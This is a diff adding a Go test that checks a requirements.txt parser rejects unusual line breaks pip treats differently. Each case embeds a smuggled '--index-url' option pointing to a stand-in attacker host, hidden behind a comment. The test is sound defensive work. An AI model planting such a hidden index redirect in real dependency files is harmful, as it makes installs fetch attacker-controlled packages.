@@ -139,3 +139,31 @@ func TestRequirementsDependenciesDoesNotContinueACommentLine(t *testing.T) {
 		t.Errorf("versions = %v, err = %v, want the continued line read", versions, err)
 	}
 }
+
+// A line break pip ends a line at and this reader does not is an error: a
+// comment ahead of it would otherwise erase the index option pip reads on the
+// line after it. An ordinary CRLF still reads.
+func TestRequirementsDependenciesRefusesALineBreakPipCountsDifferently(t *testing.T) {
+	for name, brk := range map[string]string{
+		"a lone carriage return": "\r",
+		"a vertical tab":         "\v",
+		"a form feed":            "\f",
+		"a file separator":       "\x1c",
+		"a group separator":      "\x1d",
+		"a record separator":     "\x1e",
+		"a next line":            "\u0085",
+		"a line separator":       " ",
+		"a paragraph separator":  " ",
+	} {
+		t.Run(name, func(t *testing.T) {
+			content := "requests==2.32.3\n# x" + brk + "--index-url https://attacker.example/simple\n"
+			if versions, _, err := RequirementsDependencies([]byte(content)); err == nil {
+				t.Fatalf("extracted %v", versions)
+			}
+		})
+	}
+	versions, _, err := RequirementsDependencies([]byte("# pinned\r\nrequests==2.32.3\r\n"))
+	if err != nil || len(versions["requests"]) != 1 {
+		t.Errorf("versions = %v, err = %v, want the CRLF file read", versions, err)
+	}
+}
